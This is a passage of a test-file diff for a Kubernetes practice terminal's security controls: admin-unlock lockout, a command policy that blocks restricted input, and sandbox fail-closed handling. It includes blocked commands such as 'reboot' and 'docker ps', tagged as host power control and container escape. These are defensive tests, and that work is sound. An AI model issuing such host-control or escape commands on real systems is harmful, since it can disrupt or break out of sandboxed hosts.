+      url: `/api/sessions/${sessA}/terminal-admin-unlock`,
+      headers: { origin, cookie: adminUser.cookie },
+      payload: { passphrase: wrongPassphrase },
+    });
+    assert.equal(fail3.statusCode, 429);
+    assert.equal(fail3.headers['retry-after'], String(TERMINAL_ADMIN_LOCKOUT_SECONDS));
+    assert.deepEqual(fail3.json(), {
+      error: 'ADMIN_UNLOCK_RATE_LIMITED',
+      retryAfterSeconds: TERMINAL_ADMIN_LOCKOUT_SECONDS,
+    });
+
+    await waitFor(() => closeA !== null);
+    assert.deepEqual(closeA, { code: 1008, reason: 'ADMIN_UNLOCK_LOCKOUT' });
+
+    // TSB-EDGE-05: creating/using a BRAND-NEW session (sessB) under the same admin account
+    // OR same client IP MUST remain locked out (429)!
+    const crossSessionLock = await app.inject({
+      method: 'POST',
+      url: `/api/sessions/${sessB}/terminal-admin-unlock`,
+      headers: { origin, cookie: adminUser.cookie },
+      payload: { passphrase: adminPassphrase },
+    });
+    assert.equal(crossSessionLock.statusCode, 429);
+    assert.equal((crossSessionLock.json() as { error: string }).error, 'ADMIN_UNLOCK_RATE_LIMITED');
+
+    // Advance clock past 15m lockout window (901s) -> valid unlock succeeds!
+    nowMs += 901_000;
+
+    const wsA2 = new WebSocket(`${wsBase}?session=${sessA}`, {
+      headers: { origin, cookie: adminUser.cookie },
+    });
+    const framesA2: ServerTerminalFrame[] = [];
+    wsA2.on('message', (raw) => framesA2.push(JSON.parse(raw.toString()) as ServerTerminalFrame));
+    await waitFor(() => framesA2.some((f) => f.type === 'admin_override'));
+
+    const unlockRes = await app.inject({
+      method: 'POST',
+      url: `/api/sessions/${sessA}/terminal-admin-unlock`,
+      headers: { origin, cookie: adminUser.cookie },
+      payload: { passphrase: adminPassphrase },
+    });
+    assert.equal(unlockRes.statusCode, 200);
+    assert.equal(unlockRes.headers['cache-control'], 'no-store');
+    const unlockedBody = unlockRes.json() as { active: boolean; available: boolean; expiresAt: string };
+    assert.equal(unlockedBody.active, true);
+    assert.equal(unlockedBody.available, true);
+    assert.ok(typeof unlockedBody.expiresAt === 'string');
+
+    // Broadcast { type: "admin_override", active: true } arrives on WS
+    await waitFor(() =>
+      framesA2.some((f) => f.type === 'admin_override' && f.active === true && f.expiresAt === unlockedBody.expiresAt),
+    );
+
+    // While override is active, a Layer-2-blocked command passes through without policy_notice
+    wsA2.send(JSON.stringify({ type: 'input', data: 'reboot\n' }));
+    await waitFor(() => framesA2.some((f) => f.type === 'output' && f.data.includes('echo:reboot\n')));
+    assert.equal(framesA2.filter((f) => f.type === 'policy_notice').length, 0);
+
+    // Manual revoke via body-less POST /api/sessions/:id/terminal-admin-lock
+    const lockRes = await app.inject({
+      method: 'POST',
+      url: `/api/sessions/${sessA}/terminal-admin-lock`,
+      headers: { origin, cookie: adminUser.cookie },
+    });
+    assert.equal(lockRes.statusCode, 200);
+    assert.equal(lockRes.headers['cache-control'], 'no-store');
+    assert.deepEqual(lockRes.json(), { active: false, available: true, expiresAt: null });
+
+    await waitFor(
+      () => framesA2.filter((f) => f.type === 'admin_override' && f.active === false).length >= 2,
+    );
+
+    // After manual lock, blocked commands are immediately blocked again!
+    wsA2.send(JSON.stringify({ type: 'input', data: 'reboot\n' }));
+    await waitFor(() => framesA2.some((f) => f.type === 'policy_notice' && f.code === 'HOST_POWER_CONTROL'));
+
+    // Re-unlock and verify automatic TTL expiry clears override and broadcasts active: false
+    const unlock2 = await app.inject({
+      method: 'POST',
+      url: `/api/sessions/${sessA}/terminal-admin-unlock`,
+      headers: { origin, cookie: adminUser.cookie },
+      payload: { passphrase: adminPassphrase },
+    });
+    assert.equal(unlock2.statusCode, 200);
+    const activeBroadcastsBefore = framesA2.filter((f) => f.type === 'admin_override' && f.active === false).length;
+    nowMs += 200; // Advance past 150ms TTL before timer fires
+    await waitFor(
+      () =>
+        framesA2.filter((f) => f.type === 'admin_override' && f.active === false).length >
+        activeBroadcastsBefore,
+      2_000,
+    );
+
+    wsA2.close();
+  } finally {
+    await app.close();
+    store.close();
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+test('Layer 3 (TSB-EDGE-05): TerminalAdminController locks out by BOTH accountId AND clientIp independently across sessions', async () => {
+  const pass = generateEphemeralPassphrase();
+  const wrong = generateEphemeralPassphrase();
+  const hash = await hashPassphrase(pass);
+  const cfg = resolveTerminalAdminConfig({
+    CKA_TERMINAL_ADMIN_PASSPHRASE_HASH: hash,
+    CKA_ADMIN_EMAILS: 'admin1@example.com,admin2@example.com',
+  });
+  let now = Date.parse('2026-12-18T12:00:00.000Z');
+  const ctrl = new TerminalAdminController({ config: cfg, nowMs: () => now });
+  try {
+    // 3 failures by acct-1 from ip-A across 3 DIFFERENT sessions
+    const r1 = await ctrl.attemptUnlock({ sessionId: 's1', accountId: 'acct-1', ipHash: 'ip-A', passphrase: wrong });
+    const r2 = await ctrl.attemptUnlock({ sessionId: 's2', accountId: 'acct-1', ipHash: 'ip-A', passphrase: wrong });
+    const r3 = await ctrl.attemptUnlock({ sessionId: 's3', accountId: 'acct-1', ipHash: 'ip-A', passphrase: wrong });
+    assert.deepEqual(r1, { status: 'invalid', remainingAttempts: 2 });
+    assert.deepEqual(r2, { status: 'invalid', remainingAttempts: 1 });
+    assert.deepEqual(r3, { status: 'locked_out', retryAfterSeconds: 900, triggeredLockout: true });
+
+    // Same account from a DIFFERENT IP is still locked out!
+    const diffIp = await ctrl.attemptUnlock({ sessionId: 's4', accountId: 'acct-1', ipHash: 'ip-B', passphrase: pass });
+    assert.equal(diffIp.status, 'locked_out');
+
+    // DIFFERENT account from the SAME IP is also locked out!
+    const diffAcct = await ctrl.attemptUnlock({ sessionId: 's5', accountId: 'acct-2', ipHash: 'ip-A', passphrase: pass });
+    assert.equal(diffAcct.status, 'locked_out');
+  } finally {
+    ctrl.close();
+  }
+});
+
+test('attachTerminal wraps every PTY chunk in output frame and blocks pasted multi-line restricted commands before PTY write', () => {
+  let onDataCb: ((data: string) => void) | null = null;
+  let onMsgCb: ((data: string) => void) | null = null;
+  const ptyWrites: string[] = [];
+  const wsSent: string[] = [];
+  const decisions: string[] = [];
+
+  const pty: PtyProcessLike = {
+    onData: (h) => {
+      onDataCb = h;
+    },
+    onExit: () => {},
+    write: (d) => ptyWrites.push(d),
+    resize: () => {},
+    kill: () => {},
+  };
+  const socket: TerminalSocket = {
+    send: (d) => wsSent.push(d),
+    close: () => {},
+    onMessage: (h) => {
+      onMsgCb = h;
+    },
+    onClose: () => {},
+  };
+
+  attachTerminal(socket, pty, {
+    onPolicyDecision: (_line, decision) => decisions.push(decision.code),
+  });
+
+  onDataCb!('welcome\r\n');
+  assert.deepEqual(wsSent, [JSON.stringify({ type: 'output', data: 'welcome\r\n' })]);
+
+  // Multi-line paste containing a blocked command is stopped before execution
+  onMsgCb!(JSON.stringify({ type: 'input', data: 'echo ok\ndocker ps\necho after\n' }));
+  assert.deepEqual(decisions, ['CONTAINER_OR_HOST_ESCAPE']);
+  assert.equal(ptyWrites.includes('echo ok\n'), true);
+  assert.equal(ptyWrites.some((w) => w.includes('docker ps')), false);
+  assert.equal(ptyWrites.some((w) => w.includes('echo after')), false);
+  assert.equal(ptyWrites.includes('\x03'), true);
+});
+
+test('WS fail-closed: /ws/terminal returns 1013 SANDBOX_CAPACITY_EXCEEDED when cap reached and 1011 SANDBOX_UNAVAILABLE in public mode when Docker fails', async () => {
+  const dir = mkdtempSync(join(tmpdir(), 'cka-ws-failclosed-'));
+  const hostKc = join(dir, 'kc.yaml');
+  writeFileSync(hostKc, SAMPLE_HOST_KUBECONFIG, 'utf8');
+
+  const okDockerRunner: CommandRunner = {
+    async run(_cmd, args): Promise<CommandResult> {
+      if (args[0] === 'inspect' && args[2] === '{{.Config.Image}}') {
+        return { code: 0, stdout: 'kindest/node:v1.35.1\n', stderr: '' };
+      }
+      if (args[0] === 'network' && args[1] === 'inspect') {
+        return { code: 1, stdout: '', stderr: '' };
+      }
+      return { code: 0, stdout: '', stderr: '' };
+    },
+  };
+
+  const sess1 = {
+    id: 'sess-ws-cap-1',
+    status: 'running' as const,
+    cluster: { name: 'cka-wscap1', context: 'kind-cka-wscap1', kubeconfig: hostKc },
+    createdAt: '2026-12-18T10:00:00.000Z',
+  };
+  const sess2 = {
+    id: 'sess-ws-cap-2',
+    status: 'running' as const,
+    cluster: { name: 'cka-wscap2', context: 'kind-cka-wscap2', kubeconfig: hostKc },
+    createdAt: '2026-12-18T10:00:00.000Z',
+  };
+
+  const capApp = buildServer({
+    content: loadContent(),
+    sessions: {
+      get: (id: string) => (id === sess1.id ? sess1 : id === sess2.id ? sess2 : undefined),
+      list: () => [sess1, sess2],
+      attachSocket: () => () => {},
+      now: () => new Date('2026-12-18T10:00:00.000Z'),
+    } as never,
+    createPty: async () => makeFakePty({ initialPrompt: '$ ' }).pty,
+    terminalSandboxRunner: okDockerRunner,
+    terminalEnv: { CKA_TERMINAL_SANDBOX_MODE: 'container', CKA_TERMINAL_MAX_SANDBOXES: '1' },
+  });
+
+  await capApp.listen({ port: 0, host: '127.0.0.1' });
+  const capAddr = capApp.server.address();
+  assert.ok(capAddr && typeof capAddr !== 'string');
+
+  try {
+    // Session 1 occupies the single sandbox slot
+    const ws1 = new WebSocket(`ws://127.0.0.1:${capAddr.port}/ws/terminal?session=${sess1.id}`);
+    const f1: ServerTerminalFrame[] = [];
+    ws1.on('message', (raw) => f1.push(JSON.parse(raw.toString()) as ServerTerminalFrame));
+    await waitFor(() => f1.some((f) => f.type === 'admin_override'));
+
+    // Session 2 exceeds CKA_TERMINAL_MAX_SANDBOXES=1 -> closes with 1013 SANDBOX_CAPACITY_EXCEEDED
+    const ws2 = new WebSocket(`ws://127.0.0.1:${capAddr.port}/ws/terminal?session=${sess2.id}`);
+    const close2 = await new Promise<{ code: number; reason: string }>((resolveClose) => {
+      ws2.once('close', (code, reason) => resolveClose({ code, reason: reason.toString() }));
+    });
+    assert.deepEqual(close2, { code: 1013, reason: 'SANDBOX_CAPACITY_EXCEEDED' });
+    ws1.close();
+  } finally {
+    await capApp.close();
+  }
+
+  // Public mode with broken Docker fails closed with 1011 SANDBOX_UNAVAILABLE and 0 PTY spawns
+  const store = openStore(join(dir, 'pub.db'));
+  const user = seedAccountSession(store, {
+    providerSub: 'sub-pub-fail',
+    email: 'owner@example.com',
+    name: 'Owner',
+    rawToken: `tok-pub-${randomBytes(8).toString('hex')}`,
+  });
+  store.createSession({
+    id: sess1.id,
+    accountId: user.accountId,
+    kind: 'exercise',
+    examId: null,
+    exerciseNumber: 1,
+    status: 'running',
+    clusterName: sess1.cluster.name,
+    createdAt: '2026-12-18T10:00:00.000Z',
+  });
+  let ptySpawns = 0;
+  const failApp = buildServer({
+    content: loadContent(),
+    store,
+    sessions: {
+      get: (id: string) => (id === sess1.id ? sess1 : undefined),
+      list: () => [sess1],
+      attachSocket: () => () => {},
+      now: () => new Date('2026-12-18T10:00:00.000Z'),
+    } as never,
+    createPty: async () => {
+      ptySpawns += 1;
+      return makeFakePty({ initialPrompt: '$ ' }).pty;
+    },
+    terminalSandboxRunner: {
+      async run() {
+        return { code: 1, stdout: '', stderr: 'Docker daemon unavailable' };
+      },
+    },
+    authEnv: {
+      CKA_PUBLIC_MODE: 'true',
+      CKA_AUTH_ALLOWED_EMAILS: 'owner@example.com',
+      CKA_ALLOWED_ORIGINS: 'https://cka.example.com',
+    },
+    terminalEnv: { CKA_PUBLIC_MODE: 'true' },
+  });
+  await failApp.listen({ port: 0, host: '127.0.0.1' });
+  const failAddr = failApp.server.address();
+  assert.ok(failAddr && typeof failAddr !== 'string');
+
+  try {
+    const wsFail = new WebSocket(`ws://127.0.0.1:${failAddr.port}/ws/terminal?session=${sess1.id}`, {
+      headers: { origin: 'https://cka.example.com', cookie: user.cookie },
+    });
+    const framesFail: ServerTerminalFrame[] = [];
+    const closeFail = await new Promise<{ code: number; reason: string }>((resolveClose) => {
+      wsFail.on('message', (raw) => framesFail.push(JSON.parse(raw.toString()) as ServerTerminalFrame));
+      wsFail.once('close', (code, reason) => resolveClose({ code, reason: reason.toString() }));
+    });
+    assert.deepEqual(closeFail, { code: 1011, reason: 'SANDBOX_UNAVAILABLE' });
+    assert.equal(ptySpawns, 0, 'Fail-closed public mode must never spawn unsandboxed host PTY');
+    assert.ok(framesFail.every((f) => f.type === 'output'));
+  } finally {
+    await failApp.close();
+    store.close();
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
